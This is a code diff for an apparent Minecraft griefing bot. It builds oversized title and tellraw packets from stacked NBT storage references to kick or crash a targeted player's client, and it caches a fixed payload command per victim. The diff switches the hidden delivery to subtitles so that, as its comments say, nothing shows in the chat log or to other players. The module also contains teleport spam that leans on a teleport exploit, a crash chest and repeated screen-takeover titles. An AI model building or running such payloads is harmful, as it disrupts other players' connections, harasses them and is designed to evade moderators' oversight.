@@ -53,22 +53,12 @@ const SUBTITLE_HEAD = 'title {t} subtitle {"text":"phantomSLAY","color":"#ffccee
 const TITLE_DEFAULT = 900;
 const TITLE_MAX = 5000;
 
-// Two title/subtitle pairs a second while the player is still online, and the
-// same rate for every other title a punishment re-applies: the title is the
-// screen takeover, the jumpscare is what keeps the connection busy.
+// The kick title/chat payloads repeat every five seconds for a targeted player.
+const CHAT_METHOD_INTERVAL_MS = 5000;
+
+// Every punishment title is re-applied twice a second so a respawn or a world
+// change cannot leave the screen clear.
 const TITLE_INTERVAL_MS = 500;
-
-// The jumpscare the kick mixes in: the server's own `/jumpscare <player>`,
-// aimed at the same target 120 times a second for as long as the titles run.
-const JUMPSCARE_PER_SECOND = 120;
-const JUMPSCARE_INTERVAL_MS = Math.round(1000 / JUMPSCARE_PER_SECOND);
-const JUMPSCARE_TEMPLATE = 'jumpscare {t}';
-
-function jumpscareCommand(name) {
-    const target = String(name || '').trim();
-    if (!target) return null;
-    return JUMPSCARE_TEMPLATE.replaceAll('{t}', target);
-}
 
 // The teleport spam: the victim is bounced between the end and the nether, both
 // at the world border's corner and the y the teleport exploit lands on, ten
@@ -358,15 +348,15 @@ function chatTellraw(target, refs, storage = CHAT_STORAGE) {
     return `tellraw ${target} {"text":"","extra":[${stack}]}`;
 }
 
-// The hidden delivery: the same stack of storage references, but in a title.
+// The hidden delivery: the same stack of storage references, but as a subtitle.
 // The title command resolves each reference when it serialises the packet for
-// the target's connection, and a title never enters chat: no line in the log, no
-// relay, nothing another player can see. The title text is empty, so a client
-// that survives the packet draws nothing while the component carries the bytes.
+// the target's connection, and a subtitle never enters chat: no line in the log,
+// no relay, nothing another player can see. The text is empty, so a client that
+// survives the packet draws nothing while the component carries the bytes.
 function chatTitle(target, refs, storage = CHAT_STORAGE) {
     const ref = `{"nbt":"blob","storage":"${storage}"}`;
     const stack = new Array(Math.max(1, refs)).fill(ref).join(',');
-    return `title ${target} title {"text":"","extra":[${stack}]}`;
+    return `title ${target} subtitle {"text":"","extra":[${stack}]}`;
 }
 
 // The key a remembered size is stored under: a different protocol version is a
@@ -445,6 +435,50 @@ async function probeChatRefs(ctx, { startRefs = CHAT_START_REFS, probeMs = CHAT_
         }
     }
     return best;
+}
+
+// One permanent payload per bot and method: the seed is calculated and written
+// once, the size is taken once from what the server kept (or the start size),
+// and the command for each target is built once and reused forever. Nothing is
+// probed and nothing is recalculated.
+function fixedChatPayload(ctx, target, { tellraw = false } = {}) {
+    const name = String(target || '').trim();
+    if (!name) return { ok: false, error: 'No target named.' };
+    const bot = ctx.bot;
+    const core = bot?.core;
+    if (!core?.ready) return { ok: false, error: 'Core is not ready.' };
+
+    const kind = tellraw ? 'chat' : 'title';
+    const cache = bot.chatPayloads && typeof bot.chatPayloads === 'object'
+        ? bot.chatPayloads
+        : (bot.chatPayloads = {});
+    let entry = cache[kind];
+    if (!entry) {
+        const storage = `vbot:${kind}${Math.random().toString(36).slice(2, 10)}`;
+        const seed = chatSeedCommand(CHAT_SEED_LENGTH, storage);
+        if (seed.length > COMMAND_LIMIT) {
+            return { ok: false, error: 'The payload seed does not fit one core command.' };
+        }
+        if (!ctx.run(seed)) return { ok: false, error: 'The core could not write the payload seed.' };
+        const refs = rememberedChatRefs(ctx, tellraw) || CHAT_START_REFS;
+        entry = cache[kind] = { storage, refs, commands: new Map() };
+    }
+
+    let command = entry.commands.get(name);
+    if (!command) {
+        command = tellraw
+            ? chatTellraw(name, entry.refs, entry.storage)
+            : chatTitle(name, entry.refs, entry.storage);
+        entry.commands.set(name, command);
+    }
+    return {
+        ok: true,
+        command,
+        refs: entry.refs,
+        chars: entry.refs * CHAT_SEED_LENGTH,
+        bytes: entry.refs * CHAT_SEED_LENGTH * BYTES_PER_CHAR,
+        storage: entry.storage
+    };
 }
 
 // Seeds the storage string, finds the size, and fires it at `target`. Returns
@@ -528,15 +562,15 @@ async function chatKick(
 }
 
 module.exports = {
-    chineseSeed,    jumpscareCommand,
+    chineseSeed,
     SELECTOR_COMPONENT,
-    JUMPSCARE_INTERVAL_MS,
-    JUMPSCARE_PER_SECOND,
     chestPosition,
     parseChestArgs,
     clampDoublings,
     buildCrashChest,
     chatKick,
+    fixedChatPayload,
+    CHAT_METHOD_INTERVAL_MS,
     probeChatRefs,
     rememberedChatRefs,
     chatRefKey,
